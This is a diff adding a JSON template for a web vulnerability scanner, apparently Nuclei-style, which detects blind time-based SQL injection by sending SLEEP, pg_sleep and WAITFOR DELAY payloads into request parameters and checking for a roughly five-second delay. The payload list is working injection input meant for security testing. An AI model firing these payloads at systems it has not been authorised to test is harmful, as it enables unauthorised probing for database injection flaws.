@@ -1,0 +1,22 @@
+{
+  "id": "sqli-time-based",
+  "type": "fuzz",
+  "attack": "params",
+  "vuln_type": "sqli",
+  "info": {
+    "name": "SQL Injection (blind time-based)",
+    "severity": "high",
+    "type": "sqli",
+    "description": "Payload de SLEEP/WAITFOR atrasa a resposta - indicio de SQLi cego.",
+    "tags": ["sqli", "injection", "blind", "fuzz"]
+  },
+  "payloads": [
+    "1' AND SLEEP(5)-- -", "1\" AND SLEEP(5)-- -", "1) AND SLEEP(5)-- -",
+    "1 AND SLEEP(5)", "' AND SLEEP(5) AND '1'='1",
+    "1' AND pg_sleep(5)-- -", "1'; WAITFOR DELAY '0:0:5'-- -"
+  ],
+  "matchers_condition": "and",
+  "matchers": [
+    {"type": "time", "seconds": 5, "slack": 1.8}
+  ]
+}
